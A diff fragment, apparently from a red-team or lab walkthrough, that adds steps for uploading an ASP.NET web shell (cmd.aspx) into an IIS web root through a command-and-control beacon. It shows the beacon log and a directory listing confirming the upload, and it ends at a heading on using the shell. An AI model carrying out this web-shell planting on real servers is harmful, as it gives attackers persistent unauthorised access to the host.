@@ -322,3 +322,31 @@ https://github.com/tennc/webshell/blob/master/fuzzdb-webshell/asp/cmd.aspx
 
 Ill download this to my machine then upload it through the beacon
 
+```python
++-------------------------------------------------------------------------------------+
+
+[27/12 18:22:13] ethan [e60c4667] beacon > upload ~/hsm/evasive/cmd.aspx C:/inetpub/wwwroot/cmd.aspx
+[27/12 18:22:13] [*] Task: upload file
+[27/12 18:22:14] [*] Agent called server, sent [1.58 Kb]
+[27/12 18:22:14] [+] File successfully uploaded
+
++--- Task [e60c4667] closed ----------------------------------------------------------+
+
+[27/12 18:22:16] ethan [16f9df9d] beacon > ls
+[27/12 18:22:16] [*] Task: list files
+[27/12 18:22:20] [*] Agent called server, sent [18 bytes]
+[27/12 18:22:20] [+] Listing 'C:\inetpub\wwwroot'
+ Type     Size           Last Modified         Name
+ ----     ---------      ----------------      ----
+ dir                     12/10/2025 21:20      aspnet_client
+          1.51 Kb        27/12/2026 18:22      cmd.aspx
+          0.69 Kb        12/10/2025 21:20      iisstart.htm
+          97.37 Kb       12/10/2025 21:20      iisstart.png
+
++--- Task [16f9df9d] closed ----------------------------------------------------------+
+```
+
+Now the file is uploaded
+
+# Using the web shell
+
